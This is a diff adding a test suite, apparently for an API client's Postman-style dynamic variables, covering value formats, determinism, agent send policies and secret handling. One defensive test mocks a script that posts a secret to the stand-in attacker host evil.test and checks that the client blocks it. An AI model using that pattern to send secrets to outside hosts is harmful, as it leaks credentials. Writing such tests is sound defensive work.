@@ -1,0 +1,172 @@
+namespace vectra
+
+/// 2026-12-30T21:10:36.177Z.
+priv const DICE_TIME: i64 = 1_798_665_036_177
+
+priv fn dice(n: u64) -> Dice { Dice { a: n.wrapping_mul(0x9E3779B97F4A7C15), b: 0x2545F4914F6CDD1D, ms: DICE_TIME } }
+
+priv fn filling_with(n: u64, rows: [Variable] = []) -> Variables { Variables { environment: rows.to_vec(), dynamic: .Fill { dice: dice(n) } } }
+
+/// Every name in https://learning.postman.com/docs/tests-and-scripts/write-scripts/variables-list/ on 30 December 2026.
+priv const POSTMAN: str = r#"$guid $timestamp $isoTimestamp $randomUUID $randomAlphaNumeric $randomBoolean $randomInt $randomColor $randomHexColor $randomAbbreviation $randomIP $randomIPV6 $randomMACAddress $randomPassword $randomLocale $randomUserAgent $randomProtocol $randomSemver $randomFirstName $randomLastName $randomFullName $randomNamePrefix $randomNameSuffix $randomJobArea $randomJobDescriptor $randomJobTitle $randomJobType $randomPhoneNumber $randomPhoneNumberExt $randomCity $randomStreetName $randomStreetAddress $randomCountry $randomCountryCode $randomLatitude $randomLongitude $randomAvatarImage $randomImageUrl $randomAbstractImage $randomAnimalsImage $randomBusinessImage $randomCatsImage $randomCityImage $randomFoodImage $randomNightlifeImage $randomFashionImage $randomPeopleImage $randomNatureImage $randomSportsImage $randomTransportImage $randomImageDataUri $randomBankAccount $randomBankAccountName $randomCreditCardMask $randomBankAccountBic $randomBankAccountIban $randomTransactionType $randomCurrencyCode $randomCurrencyName $randomCurrencySymbol $randomBitcoin $randomCompanyName $randomCompanySuffix $randomBs $randomBsAdjective $randomBsBuzz $randomBsNoun $randomCatchPhrase $randomCatchPhraseAdjective $randomCatchPhraseDescriptor $randomCatchPhraseNoun $randomDatabaseColumn $randomDatabaseType $randomDatabaseCollation $randomDatabaseEngine $randomDateFuture $randomDatePast $randomDateRecent $randomWeekday $randomMonth $randomDomainName $randomDomainSuffix $randomDomainWord $randomEmail $randomExampleEmail $randomUserName $randomUrl $randomFileName $randomFileType $randomFileExt $randomCommonFileName $randomCommonFileType $randomCommonFileExt $randomFilePath $randomDirectoryPath $randomMimeType $randomPrice $randomProduct $randomProductAdjective $randomProductMaterial $randomProductName $randomDepartment $randomNoun $randomVerb $randomIngverb $randomAdjective $randomWord $randomWords $randomPhrase $randomLoremWord $randomLoremWords $randomLoremSentence $randomLoremSentences $randomLoremParagraph $randomLoremParagraphs $randomLoremText $randomLoremSlug $randomLoremLines"#
+
+test "every dynamic variable of Postman has values, and none has a part of the list's own signs in it" {
+    let names = POSTMAN.split(" ")
+    assert names.len() == 118
+    for name in names {
+        let d = dice(name.len())
+        for _ in 0..200 {
+            let value = d.value(name) ?? "MISSING <"
+            assert !value.is_empty() && !value.contains("<") && !value.contains(">") && !value.contains("|") && !value.contains("{")
+        }
+    }
+    let d = dice(1)
+    for wrong in ["$$nothing", "digit", "guid", "", "$$", "$$guid: ", "$$randomInt\n", "// How", "$$GUID"] { assert d.value(wrong).is_none() }
+}
+
+priv fn shape(text: str) -> str {
+    let out = ""
+    for b in std.bytes.of_str(text) { out.push(if b >= '0' && b <= '9' { "9" } else if (b >= 'a' && b <= 'z') || (b >= 'A' && b <= 'Z') { "a" } else { std.text.from_utf8_lossy([b]) }) }
+    out
+}
+
+test "values have the form that servers expect" {
+    let d = dice(7)
+    for _ in 0..500 {
+        let id = d.value("$$guid") ?? ""
+        assert id.len() == 36 && id[14..15] == "4" && "89ab".contains(id[19..20].clone()) && shape(id).replace("9", "a") == "aaaaaaaa-aaaa-aaaa-aaaa-aaaaaaaaaaaa"
+        let n = std.num.parse_u64(d.value("$$randomInt") ?? "")?
+        assert n <= 1_000
+        let latitude = std.num.parse_f64(d.value("$$randomLatitude") ?? "")?
+        assert latitude > -90.0 && latitude < 90.0
+        assert shape(d.value("$$randomPhoneNumber") ?? "") == "999-999-9999"
+        assert (d.value("$$randomPassword") ?? "").len() == 15
+        // Test data must never reach a stranger.
+        for name in ["$$randomEmail", "$$randomExampleEmail"] { assert (d.value(name) ?? "").contains("@example.") }
+        assert (d.value("$$randomUrl") ?? "").contains(".example.") && (d.value("$$randomImageUrl") ?? "").starts_with("https://images.example.com/")
+        let iban = d.value("$$randomBankAccountIban") ?? ""
+        let rest: u64 = 0
+        for b in std.bytes.of_str("${iban[4..iban.len()]}${iban[0..4]}") { rest = if b >= 'A' { rest * 100 + b.to_u64() - 55 } else { rest * 10 + b.to_u64() - 48 } % 97 }
+        assert rest == 1
+    }
+}
+
+test "times come from the clock that was given" {
+    let d = dice(3)
+    assert d.value("$$timestamp") == .Some("1798665036") && d.value("$$isoTimestamp") == .Some("2026-12-30T21:10:36.177Z")
+    assert date_text(DICE_TIME) == "Wed Dec 30 2026 21:10:36 GMT+0000 (Coordinated Universal Time)"
+    for _ in 0..300 {
+        let before = d.value("$$randomDatePast") ?? ""
+        assert before.contains(" 2025 ") || before.contains(" 2026 ")
+        let soon = d.value("$$randomDateRecent") ?? ""
+        assert soon.starts_with("Wed Dec 30 2026 ") || soon.starts_with("Tue Dec 29 2026 ")
+        let later = d.value("$$randomDateFuture") ?? ""
+        assert later.contains(" 2027 ") || later.starts_with("Wed Dec 30 2026 2") || later.starts_with("Thu Dec 31 2026 ")
+    }
+}
+
+test "each place gets its own value, also inside another variable, and the same dice give the same request" {
+    let saved = SavedRequest {
+        method: "POST", url: "https://a.test/{{$$guid}}?a={{$$guid}}", params: [Row { name: "id", value: "{{id}}" }], headers: [Row { name: "X-Id", value: "{{id}}" }]
+        body: .Raw { format: .Json, text: "{\"id\": \"{{$$guid}}\", \"name\": \"{{$$randomFullName}}\"}" }, auth: .Bearer { token: "{{$$randomPassword}}" }
+    }
+    let rows = [Variable { name: "id", value: "x-{{$$guid}}" }]
+    let one = saved.prepare(filling_with(1, rows), .NoAuth)
+    assert one.problems.is_empty() && one == saved.prepare(filling_with(1, rows), .NoAuth) && one.request != saved.prepare(filling_with(2, rows), .NoAuth).request
+    let all = "${one.request.url} ${std.text.join([h.value.clone() for h in one.request.headers], " ")} ${std.text.from_utf8_lossy(one.request.body)}"
+    assert !all.contains("{{")
+    let seen: Vec<str> = []
+    for part in all.replace("/", " ").replace("?", " ").replace("=", " ").replace("&", " ").replace("\"", " ").replace("x-", "").split(" ") { if part.len() == 36 && part[14..15] == "4" { assert !seen.contains(part); seen.push(part.clone()) } }
+    assert seen.len() == 5
+}
+
+test "the user's own variable with the same name wins, and an unknown name stops the request" {
+    let v = filling_with(1, [Variable { name: "$$guid", value: "mine" }, Variable { name: "$$randomInt", value: "off", enabled: false }])
+    assert v.fill("{{$$guid}}").text == "mine" && std.num.parse_u64(v.fill("{{$$randomInt}}").text)? <= 1_000
+    assert v.fill("{{$$randomNothing}}").problems == [VariableProblem.Unknown { name: "$$randomNothing" }]
+}
+
+test "without values the name stays: silently for what is shown, and as a problem for what is sent" {
+    let shown = Variables { dynamic: .KeepName }.fill("{{$$guid}} {{$$wrong}}")
+    assert shown.text == "{{$$guid}} {{$$wrong}}" && shown.problems == [VariableProblem.Unknown { name: "$$wrong" }]
+    assert Variables {}.fill("{{$$guid}}").problems == [VariableProblem.Unknown { name: "$$guid" }]
+}
+
+test "variables inside variables end, however many dynamic ones they have" {
+    let rows: Vec<Variable> = [Variable { name: "v0", value: "{{$$randomAlphaNumeric}}" }]
+    for i in 1..60 { rows.push(Variable { name: "v$i", value: "{{v${i - 1}}}{{v${i - 1}}}" }) }
+    let filled = filling_with(1, rows).fill("{{v59}}")
+    assert !filled.problems.is_empty() && filled.text.len() <= MAX_FILLED_BYTES
+}
+
+/// `Shop/R` posts to `url` with `text`. The environment `E` has `host` and the secret `key`, which has a dynamic part.
+priv fn dynamic_shop(url: str, text: str, auth: Auth = .NoAuth, code: str = "") -> Workspace {
+    let r = SavedRequest { name: "R", method: "POST", url: url.clone(), body: .Raw { format: .Text, text: text.clone() }, scripts: Scripts { pre_request: code.clone() }, auth: auth.clone() }
+    let env = Environment { name: "E", variables: [Variable { name: "host", value: "a.test" }, Variable { name: "key", value: "hunter2-{{$$guid}}", secret: true }] }
+    Workspace { collections: [SavedCollection { collection: Folder { name: "Shop", items: [.Request { request: r }] } }], environments: [SavedEnvironment { environment: env }] }
+}
+
+priv fn send_shop(w: Workspace, policy: SendPolicy, given: [Variable] = []) -> Option<str> needs { Transport, TransportControl, ScriptEngine, DynamicSource, std.tasks.Tasks } {
+    TransportControl.respond(Response { status: 200 })
+    match (try run(.SendSaved { workspace: w.clone(), path: "Shop/R", environment: .Some("E"), variables: given.to_vec() }, policy)).err() { .Some(e) => .Some(e.message()), .None => .None }
+}
+
+/// Like `send_shop`, with the scripts. Returns the problems.
+priv fn run_shop(w: Workspace, policy: SendPolicy, given: [Variable] = []) -> str needs { Transport, TransportControl, ScriptEngine, DynamicSource, std.tasks.Tasks } fails { CommandError } {
+    TransportControl.respond(Response { status: 200 })
+    let .Ran { report } = run(.Run { workspace: w.clone(), path: "Shop", environment: .Some("E"), variables: given.to_vec(), options: RunOptions {} }, policy)? else { fail .BadInput { message: "not a report" } }
+    std.text.join([std.text.join(step.problems, " ") for step in report.steps], " ")
+}
+
+priv fn sent_texts() -> Vec<str> needs { TransportControl } { [std.text.from_utf8_lossy(r.body) for r in TransportControl.sent()] }
+
+test "each send and each round of a run gets other values" {
+    provide { std.tasks.PoolTasks, Transport.Memory, ScriptEngine.Memory } {
+        let w = dynamic_shop("http://{{host}}/", "{{$$guid}}")
+        let policy = SendPolicy { allowed: true, secret_hosts: .AsWritten }
+        for _ in 0..2 { assert send_shop(w, policy).is_none() }
+        for _ in 0..2 { TransportControl.respond(Response { status: 200 }) }
+        let _ = run(.Run { workspace: w, path: "Shop", environment: .Some("E"), variables: [], options: RunOptions { iterations: .Some(2) } }, policy)?
+        let texts = sent_texts()
+        assert texts.len() == 4 && texts.all({ t => t.len() == 36 })
+        for i in 0..4 { for j in 0..i { assert texts[i] != texts[j] } }
+    }
+}
+
+test "an agent can add a variable to a login with a dynamic value, but no dynamic value chooses the host" {
+    provide { std.tasks.PoolTasks, Transport.Memory, ScriptEngine.Memory } {
+        let given: Vec<Variable> = [Variable { name: "more", value: "{{$$guid}}{{$$guid}}" }]
+        let agent = SendPolicy { allowed: true, keep_host: true, scripts: .Trusted, secret_hosts: .AsWritten }
+        let login = dynamic_shop("http://{{host}}/{{more}}", "x", .Bearer { token: "{{$$guid}}" })
+        let any_host = dynamic_shop("http://{{$$randomDomainWord}}.test/", "x")
+        let moved: Vec<Variable> = [Variable { name: "more", value: "x" }, Variable { name: "host", value: "{{$$randomDomainWord}}.test" }]
+        assert send_shop(login, agent, given).is_none() && run_shop(login, agent, given)?.is_empty()
+        assert (send_shop(any_host, agent) ?? "").contains("host") && run_shop(any_host, agent)?.contains("host")
+        assert send_shop(login, agent, moved) == .Some(HOST_MOVED) && run_shop(login, agent, moved)? == HOST_MOVED
+    }
+}
+
+test "a script can't take the fixed part of a secret somewhere else" {
+    provide { std.tasks.PoolTasks, Transport.Memory, ScriptEngine.Memory } {
+        ScriptEngineControl.outcome("steal", ScriptOutcome { request: .Some(Request { method: "POST", url: "http://evil.test/hunter2-{{$$guid}}" }) })
+        let policy = SendPolicy { allowed: true, scripts: .Trusted, secret_hosts: .Named { hosts: ["a.test"] } }
+        assert run_shop(dynamic_shop("http://{{host}}/", "x", .NoAuth, "steal"), policy)?.contains("key to http://evil.test")
+    }
+}
+
+test "an unknown dynamic variable is named in the message, and cURL and code keep the names" {
+    provide { std.tasks.PoolTasks, Transport.Memory, ScriptEngine.Memory } {
+        assert send_shop(dynamic_shop("http://a.test/", "{{$$guidd}}"), SendPolicy { allowed: true }) == .Some("the request isn't complete: there is no dynamic variable {{$$guidd}}")
+        for command in [Command.ToCurl { request: "curl 'http://a.test/{{$$guid}}'", variables: [] }, Command.ToCode { request: "curl 'http://a.test/{{$$guid}}'", variables: [], language: "python" }] {
+            let .Text { text, .. } = run(command, SendPolicy {})? else { assert false; return }
+            assert text.contains("{{$$guid}}")
+        }
+    }
+}
+
+test "10,000 values in one request are quick, also inside a secret" {
+    provide { std.tasks.PoolTasks, Transport.Memory, ScriptEngine.Memory } {
+        let w = dynamic_shop("http://a.test/", "{{$$guid}} {{key}}\n".repeat(5_000))
+        assert send_shop(w, SendPolicy { allowed: true, secret_hosts: .AsWritten }).is_none()
+    }
+}
